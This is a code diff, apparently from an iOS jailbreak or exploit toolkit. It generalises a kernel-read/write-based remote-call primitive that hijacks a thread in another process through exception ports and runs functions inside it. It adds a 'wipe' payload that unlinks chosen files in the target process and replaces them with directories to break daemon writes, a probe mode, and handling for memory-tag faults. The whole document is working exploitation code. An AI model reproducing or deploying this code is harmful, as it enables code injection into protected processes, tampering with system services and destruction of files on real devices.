@@ -729,8 +729,144 @@ static BOOL RCDuoRunOverlay(RCDuoAddressSpace* space, uint64_t targetThread, uin
     RCLog(logger, @"RC DUO CALL overlay=PASS window=0x%016llx icon=bouncing-terminus", window);
     return YES;
 }
-static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
+/* BLACKLIST//27 wipe payload: inside the target process, for each path,
+ * unlink(path) then mkdir(path, 0755) — replacing the file with a directory
+ * of the same name so the owning daemon fails every later write
+ * (EISDIR/ENOENT), which is exactly the persistence trick Omega used from a
+ * sparse restore. Per-path signed return values are written to `results`.
+ * The remote buffer is deliberately not freed: the overlay above leaks the
+ * same way, and an extra dispatch after the last path would only add a new
+ * failure mode to a session that is about to be torn down. */
+static BOOL RCDuoRunWipe(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending,
+                         BOOL* pendingActive, NSArray<NSString*>* paths, NSMutableDictionary<NSString*, NSDictionary<NSString*, NSNumber*>*>* results, krw_log_block_t logger,
+                         NSError** error) {
+    void* mallocFn = dlsym(RTLD_DEFAULT, "malloc");
+    void* setjmpFn = dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = dlsym(RTLD_DEFAULT, "_setjmp");
+    void* unlinkFn = dlsym(RTLD_DEFAULT, "unlink");
+    void* mkdirFn = dlsym(RTLD_DEFAULT, "mkdir");
+    void* accessFn = dlsym(RTLD_DEFAULT, "access");
+    if (!mallocFn || !setjmpFn || !unlinkFn || !mkdirFn || !accessFn) return RCFail(error, 180, @"wipe symbols were unavailable in the target process");
+    if (!paths.count || !results) return RCFail(error, 181, @"wipe requested with no paths or no results table");
+
+    size_t totalLength = 0;
+    for (NSString* path in paths) totalLength += path.length + 1;
+    if (!totalLength || totalLength > 0x10000) return RCFail(error, 182, @"wipe path table is empty or too large");
+
+    NSMutableData* table = [NSMutableData dataWithLength:totalLength];
+    char* tableBytes = (char*)table.mutableBytes;
+    size_t length = 0;
+    NSMutableArray<NSNumber*>* offsets = [NSMutableArray array];
+    for (NSString* path in paths) {
+        size_t offset = 0;
+        if (!RCAppendCString(tableBytes, totalLength, &length, path.fileSystemRepresentation, &offset))
+            return RCFail(error, 182, @"wipe path table overflowed while packing");
+        [offsets addObject:@(offset)];
+    }
+
+    enum { RCWipeRegisterCount = 10, RCWipeChunkSize = RCWipeRegisterCount * sizeof(uint64_t) };
+    uint64_t arguments[8] = {0};
+    uint64_t buffer = 0;
+    /* Each copy-chunk dispatch makes setjmp write a full jmp_buf (~200 bytes)
+     * at buffer+offset, including the final chunk. The overlay's 1 KiB
+     * allocation absorbs that spill; an exact-size allocation would write
+     * into the adjacent heap granule — silent corruption pre-MIE, a
+     * synchronous EMTE fault on A19. Always leave a full buffer of slack. */
+    arguments[0] = (totalLength + 0x400 + 15) & ~UINT64_C(0xf);
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, (uint64_t)(uintptr_t)mallocFn, arguments, 1, NULL, 0, &buffer, error,
+                             @"wipe-malloc") ||
+        !buffer)
+        return NO;
+    /* Same register-copy mechanism as the overlay: setjmp's jmp_buf lands in
+     * the target buffer carrying x19-x28, i.e. 80 bytes of our string table. */
+    for (size_t offset = 0; offset < length; offset += RCWipeChunkSize) {
+        uint64_t savedRegisters[RCWipeRegisterCount] = {0};
+        size_t amount = MIN(sizeof(savedRegisters), length - offset);
+        memcpy(savedRegisters, tableBytes + offset, amount);
+        arguments[0] = buffer + offset;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, (uint64_t)(uintptr_t)setjmpFn, arguments, 1, savedRegisters,
+                                 RCWipeRegisterCount, NULL, error, @"wipe-copy"))
+            return NO;
+    }
+
+    for (NSUInteger index = 0; index < paths.count; ++index) {
+        NSString* path = paths[index];
+        uint64_t remotePath = buffer + offsets[index].unsignedLongLongValue;
+        uint64_t unlinkResult = 0, mkdirResult = 0, accessResult = 0;
+        uint64_t callArgs[2] = {remotePath, 0};
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, (uint64_t)(uintptr_t)unlinkFn, callArgs, 1, NULL, 0, &unlinkResult,
+                                 error, @"wipe-unlink"))
+            return NO;
+        callArgs[1] = 0755;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, (uint64_t)(uintptr_t)mkdirFn, callArgs, 2, NULL, 0, &mkdirResult,
+                                 error, @"wipe-mkdir"))
+            return NO;
+        callArgs[1] = F_OK;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, (uint64_t)(uintptr_t)accessFn, callArgs, 2, NULL, 0, &accessResult,
+                                 error, @"wipe-access"))
+            return NO;
+        results[path] = @{
+            @"unlink" : @((int64_t)unlinkResult),
+            @"mkdir" : @((int64_t)mkdirResult),
+            @"access" : @((int64_t)accessResult),
+        };
+        RCLog(logger, @"RC DUO WIPE path=%@ unlink=%lld mkdir=%lld access=%lld", path, (long long)(int64_t)unlinkResult, (long long)(int64_t)mkdirResult,
+              (long long)(int64_t)accessResult);
+    }
+    return YES;
+}
+
+/* Probe rehearsal: exercises the exact primitives the wipe payload needs —
+ * remote malloc, the setjmp register-copy into that buffer, and a libc call
+ * taking the buffer as a path — against a nonexistent path in the target's
+ * own sandbox. A getpid-only probe would miss tag faults on the heap copy
+ * (the failure kolbicz/Cyanide issue #140 reports on SpringBoard tweak
+ * apply under MIE). Dispatch completion, not the access() result, is the
+ * pass signal: F_OK on a missing path returns -1 by design. */
+static BOOL RCDuoRunProbe(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending,
+                          BOOL* pendingActive, krw_log_block_t logger, NSError** error) {
+    void* mallocFn = dlsym(RTLD_DEFAULT, "malloc");
+    void* setjmpFn = dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = dlsym(RTLD_DEFAULT, "_setjmp");
+    void* accessFn = dlsym(RTLD_DEFAULT, "access");
+    if (!mallocFn || !setjmpFn || !accessFn) return RCFail(error, 190, @"probe symbols were unavailable in the target process");
+
+    uint64_t arguments[8] = {0};
+    uint64_t buffer = 0;
+    arguments[0] = 0x400; // same slack class as the wipe allocation
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, (uint64_t)(uintptr_t)mallocFn, arguments, 1, NULL, 0, &buffer, error,
+                             @"probe-malloc") ||
+        !buffer)
+        return NO;
+    static const char probePath[] = "/nonexistent-bl27-probe";
+    uint64_t savedRegisters[10] = {0};
+    memcpy(savedRegisters, probePath, sizeof(probePath));
+    arguments[0] = buffer;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, (uint64_t)(uintptr_t)setjmpFn, arguments, 1, savedRegisters, 10, NULL,
+                             error, @"probe-copy"))
+        return NO;
+    arguments[1] = F_OK;
+    uint64_t accessResult = 0;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, (uint64_t)(uintptr_t)accessFn, arguments, 2, NULL, 0, &accessResult,
+                             error, @"probe-access"))
+        return NO;
+    RCLog(logger, @"RC DUO PROBE rehearsal=PASS buffer=0x%016llx access=%lld (expected -1, path absent)", buffer, (long long)(int64_t)accessResult);
+    return YES;
+}
+
+typedef NS_ENUM(NSInteger, RCDuoMode) {
+    RCDuoModeOverlay = 0,
+    RCDuoModeWipe = 1,
+    /* getpid-only session: proves the executor (NO_PTRAUTH state delivery,
+     * exception-port dance, teardown) inside a specific process without
+     * touching the filesystem. The MIE-tier ladder probes with this first. */
+    RCDuoModeProbe = 2,
+};
+
+static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, const char* processName, RCDuoMode mode, NSArray<NSString*>* _Nullable wipePaths,
+                               NSMutableDictionary<NSString*, NSDictionary<NSString*, NSNumber*>*>* _Nullable wipeResults, NSError** error) {
     if (gRCDuoWorkerIOQuarantined) return RCFail(error, 2, @"a previous RemoteCall retained unsafe kernel state; reboot required");
+    if (!processName || !*processName) return RCFail(error, 201, @"RemoteCall requires a target process name");
     if (!RCDemoCurrentLayout()) return RCFail(error, 1, @"RemoteCall requires a resolved layout");
     if (!krw_info().kernelBase) return RCFail(error, 2, @"KRW is not initialized");
     KRWInfo info = krw_info();
@@ -759,9 +895,9 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     RCDuoThreadState originalState = {0};
     BOOL success = NO;
     RCLog(logger, @"RC DUO BEGIN slide=0x%016llx", info.kernelSlide);
-    pid_t springBoardPID = -1;
+    pid_t targetPID = -1;
     selfTask = o->self_task;
-    if (!RCResolveProcByName("SpringBoard", &targetProc, &springBoardPID, &operationError)) {
+    if (!RCResolveProcByName(processName, &targetProc, &targetPID, &operationError)) {
         goto cleanup;
     }
     if (!RCDemoResolveTaskForProc(targetProc, &targetTask, &targetThread, &targetTro, &targetCtid)) {
@@ -773,8 +909,8 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
                                  !RCRead32(targetTask + o->task_shared_region_slide, &targetSharedCacheSlide, &operationError, @"remote-call target shared-cache slide"))) {
         goto cleanup;
     }
-    if (RCDemoPIDForName("SpringBoard") != springBoardPID) {
-        operationError = RCError(40, @"PID hash target no longer matches live SpringBoard");
+    if (RCDemoPIDForName(processName) != targetPID) {
+        operationError = RCError(40, [NSString stringWithFormat:@"PID hash target no longer matches live %s", processName]);
         goto cleanup;
     }
     if (!RCRead64(targetTro + RCThreadROActionsOffset, &originalActionsPointer, &operationError, @"thread_ro exception actions") ||
@@ -820,7 +956,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         operationError = RCError(67, @"guard exception fields were not monotonic on H18");
         goto cleanup;
     }
-    RCLog(logger, @"RC DUO TARGET pid=%d proc=0x%016llx task=0x%016llx thread=0x%016llx tro=0x%016llx ctid=0x%x list=head-oldest", springBoardPID, targetProc, targetTask, targetThread, targetTro,
+    RCLog(logger, @"RC DUO TARGET process=%s pid=%d proc=0x%016llx task=0x%016llx thread=0x%016llx tro=0x%016llx ctid=0x%x list=head-oldest", processName, targetPID, targetProc, targetTask, targetThread, targetTro,
           targetCtid);
     exceptionPort = RCCreateExceptionPort(&operationError);
     if (!MACH_PORT_VALID(exceptionPort)) goto cleanup;
@@ -881,7 +1017,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     actionsMayBeInstalled = YES;
     // The worker arms AST_GUARD only after the action is live.
     injectionPatched = YES;
-    if (!RCWaitException(exceptionPort, &pending, 10000, &operationError, @"SpringBoard EXC_GUARD")) goto cleanup;
+    if (!RCWaitException(exceptionPort, &pending, 10000, &operationError, @"target EXC_GUARD")) goto cleanup;
     pendingActive = YES;
     if (!RCExceptionIsInjectedGuard(&pending, guardCode)) {
         operationError = RCError(65, [NSString stringWithFormat:@"first trap was not the injected EXC_GUARD: exception=%u code=0x%016llx", pending.exception, pending.codeCount ? pending.code[0] : 0]);
@@ -892,8 +1028,16 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     guardFieldsPatched = NO;
     injectionPatched = NO;
     originalState = pending.state;
-    if (!targetNoPtrauthEnabled || !(originalState.flags & RCArmThreadState64NoPtrauth) || !originalState.pc || originalState.pc > kDuoUserVAMask || !originalState.sp ||
-        originalState.sp > kDuoUserVAMask) {
+    /* Validate the VA under the tag/PAC bits: on EMTE (A19/MIE) targets the
+     * delivered pc/sp may carry bits 59:56 tags, which the old `> mask`
+     * check rejected opaquely (error 168). The snapshot state itself is
+     * carried verbatim into restore, so a tagged sp survives; we only need
+     * the masked VA to be a plausible user address. Raw values are logged
+     * on failure so an MIE-tier death is diagnosable from the console. */
+    if (!targetNoPtrauthEnabled || !(originalState.flags & RCArmThreadState64NoPtrauth) || !(originalState.pc & kDuoUserVAMask) ||
+        !(originalState.sp & kDuoUserVAMask)) {
+        RCLog(logger, @"RC DUO STATE-REJECT pc=0x%016llx sp=0x%016llx flags=0x%llx noPtrauthEnabled=%d", originalState.pc, originalState.sp,
+              (unsigned long long)originalState.flags, targetNoPtrauthEnabled);
         operationError = RCError(168, @"target did not deliver a canonical no-ptrauth state");
         goto cleanup;
     }
@@ -901,27 +1045,44 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     BOOL getpidPassed = RCDuoRemoteDispatch(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, (uint64_t)(uintptr_t)getpidSymbol, NULL, 0, NULL, 0,
                                             &remotePID, &operationError, @"getpid");
     pid_t observedPID = (pid_t)remotePID;
-    BOOL overlayPassed =
-        getpidPassed && observedPID == springBoardPID && RCDuoRunOverlay(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
-    if (getpidPassed && observedPID != springBoardPID && !operationError) {
-        operationError = RCError(46, [NSString stringWithFormat:@"remote getpid returned %d, expected %d", observedPID, springBoardPID]);
+    BOOL payloadPassed = NO;
+    if (getpidPassed && observedPID == targetPID) {
+        if (mode == RCDuoModeWipe) {
+            payloadPassed = RCDuoRunWipe(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, wipePaths, wipeResults, logger, &operationError);
+        } else if (mode == RCDuoModeProbe) {
+            payloadPassed = RCDuoRunProbe(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
+            if (payloadPassed) RCLog(logger, @"RC DUO PROBE PASS process=%s pid=%d", processName, observedPID);
+        } else {
+            payloadPassed = RCDuoRunOverlay(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
+        }
+    }
+    if (getpidPassed && observedPID != targetPID && !operationError) {
+        operationError = RCError(46, [NSString stringWithFormat:@"remote getpid returned %d, expected %d", observedPID, targetPID]);
     }
     if (!pendingActive) goto cleanup;
     BOOL validReturnTrap = pending.exception == EXC_BAD_ACCESS && pending.codeCount >= 2 && pending.code[1] == UINT64_C(0x401);
-    RCDuoThreadState restoreState = validReturnTrap ? originalState : pending.state;
-    if (validReturnTrap && (!(restoreState.flags & RCArmThreadState64NoPtrauth) || !restoreState.pc || restoreState.pc > kDuoUserVAMask || !restoreState.sp || restoreState.sp > kDuoUserVAMask)) {
+    /* EMTE tag/canonical faults arrive as EXC_BAD_ACCESS with subcodes
+     * 0x106/0x107 (secondary A19 corpus; treat any non-sentinel BAD_ACCESS
+     * here as a fault-class trap, never replay the faulting state). */
+    BOOL tagFaultTrap = pending.exception == EXC_BAD_ACCESS && pending.codeCount >= 2 &&
+                        (pending.code[1] == UINT64_C(0x106) || pending.code[1] == UINT64_C(0x107));
+    if (tagFaultTrap) {
+        RCLog(logger, @"RC DUO TAGFAULT code0=0x%llx code1=0x%llx — restoring original state, not replaying fault", pending.code[0], pending.code[1]);
+    }
+    RCDuoThreadState restoreState = (validReturnTrap || tagFaultTrap) ? originalState : pending.state;
+    if (validReturnTrap && (!(restoreState.flags & RCArmThreadState64NoPtrauth) || !(restoreState.pc & kDuoUserVAMask) || !(restoreState.sp & kDuoUserVAMask))) {
         operationError = RCError(168, @"final restore state was not the canonical NO_PTRAUTH snapshot");
         goto cleanup;
     }
     if (!RCWrite64(guardWordAddress, originalGuardWord, &operationError, @"task_exc_guard restore")) goto cleanup;
     guardPatched = NO;
     if (!RCPrepareCrossProcessExceptionReply(targetThread, targetOriginalOptions, @"restore", &operationError)) goto cleanup;
-    if (!RCReplyException(&pending, &restoreState, &operationError, @"SpringBoard original state")) goto cleanup;
+    if (!RCReplyException(&pending, &restoreState, &operationError, @"target original state")) goto cleanup;
     pendingActive = NO;
     /* A rejected state reply re-delivers the 0x401 fault immediately. Keep
      * servicing the port long enough to prove that SpringBoard actually left
      * exception delivery instead of declaring success and causing a respring. */
-    if (RCWaitException(exceptionPort, &pending, 750, NULL, @"SpringBoard restore verification")) {
+    if (RCWaitException(exceptionPort, &pending, 750, NULL, @"target restore verification")) {
         pendingActive = YES;
         operationError = RCError(169, @"final thread-state restore was rejected");
         goto cleanup;
@@ -929,9 +1090,9 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     // Keep helper objects alive until every delayed model unload completes.
     if (!RCQuiesceTransport(180000, &operationError, @"post-target-resume")) goto cleanup;
     postTargetQuiesced = YES;
-    RCLog(logger, @"RC DUO RESULT function=getpid value=%d expected=%d", observedPID, springBoardPID);
-    if (!overlayPassed) {
-        if (!operationError) operationError = RCError(167, @"RemoteCall overlay failed");
+    RCLog(logger, @"RC DUO RESULT function=getpid value=%d expected=%d", observedPID, targetPID);
+    if (!payloadPassed) {
+        if (!operationError) operationError = RCError(167, @"RemoteCall payload failed");
         goto cleanup;
     }
     // Resolve the replacement thread_ro, then let XNU clear its signed action.
@@ -1066,9 +1227,10 @@ cleanup:
     return success;
 }
 
-BOOL krw_duo_remote_call(krw_log_block_t logger, NSError** error) {
+static BOOL RCDuoRunOnce(krw_log_block_t logger, const char* processName, RCDuoMode mode, NSArray<NSString*>* _Nullable wipePaths,
+                         NSMutableDictionary<NSString*, NSDictionary<NSString*, NSNumber*>*>* _Nullable wipeResults, NSError** error) {
     if (gRCDuoWorkerIO.state || !RCDuoWorkerIOConnect(&gRCDuoWorkerIO, error)) return NO;
-    BOOL passed = RCRunDuoRemoteCall(logger, error);
+    BOOL passed = RCRunDuoRemoteCall(logger, processName, mode, wipePaths, wipeResults, error);
     if (!gRCDuoWorkerIOQuarantined) {
         if (krw_transport_quiesce(180000) == KRWStatusOK) RCDuoWorkerIOClose(&gRCDuoWorkerIO);
         if (gRCDuoWorkerIO.state) {
@@ -1078,4 +1240,25 @@ BOOL krw_duo_remote_call(krw_log_block_t logger, NSError** error) {
         }
     }
     return passed;
+}
+
+BOOL krw_duo_remote_call(krw_log_block_t logger, NSError** error) {
+    return RCDuoRunOnce(logger, "SpringBoard", RCDuoModeOverlay, nil, nil, error);
+}
+
+BOOL krw_duo_probe_remote(NSString* processName, krw_log_block_t logger, NSError** error) {
+    if (!processName.length) {
+        if (error) *error = RCError(202, @"probe requires a process name");
+        return NO;
+    }
+    return RCDuoRunOnce(logger, processName.UTF8String, RCDuoModeProbe, nil, nil, error);
+}
+
+BOOL krw_duo_wipe_remote(NSString* processName, NSArray<NSString*>* paths, NSMutableDictionary<NSString*, NSDictionary<NSString*, NSNumber*>*>* results, krw_log_block_t logger,
+                         NSError** error) {
+    if (!processName.length || !paths.count || !results) {
+        if (error) *error = RCError(200, @"wipe requires a process name, at least one path, and a results table");
+        return NO;
+    }
+    return RCDuoRunOnce(logger, processName.UTF8String, RCDuoModeWipe, paths, results, error);
 }
